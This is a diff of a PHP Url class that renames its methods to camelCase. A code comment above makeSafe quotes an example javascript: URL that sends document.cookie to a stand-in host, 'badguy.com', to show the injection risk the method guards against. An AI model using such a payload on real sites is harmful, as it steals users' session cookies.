@@ -24,7 +24,7 @@ class Url extends AnObject
       $this->queryString[ func_get_arg( $i ) ] = func_get_arg( $i + 1 );
   }
 
-  static public function NewAbs( $url = '' )
+  static public function newAbs( $url = '' )
   { $url = new Url( $url );
     for ($i = 1; $i < func_num_args(); $i += 2)
       $url->queryString[ func_get_arg( $i ) ] = func_get_arg( $i + 1 );
@@ -32,7 +32,7 @@ class Url extends AnObject
     return $url;
   }    
 
-    public function Add( $arg, $value )
+    public function add( $arg, $value )
     {   assert( (func_num_args() % 2) == 0 );
         for ($i = 0; $i < func_num_args(); $i += 2)
             $this->queryString[func_get_arg($i)] = (string) func_get_arg($i+1);
@@ -47,7 +47,7 @@ class Url extends AnObject
     return $url . '?' . http_build_query( $this->queryString );
   }
 
-  public function AsAttribute()
+  public function asAttribute()
   { return '"' . htmlspecialchars( (string) $this ) . '"';
   }
 
@@ -59,13 +59,13 @@ class Url extends AnObject
   // protect ourselves from cases such as user input resulting in a URL like
   //      javascript:var x=new XMLHttpRequest();x.open("GET","//badguy.com/?x="+
   //                                                       document.cookie,true);x.send();
-  public function MakeSafe()
+  public function makeSafe()
   { // At the time of writing, class Url doesn't allow a change of protocol, so no
     // precautions need be taken.
     return $this;
   }
 
-  public function UrlEncoded()
+  public function urlEncoded()
   { return urlencode( (string) $this );
   }
 }
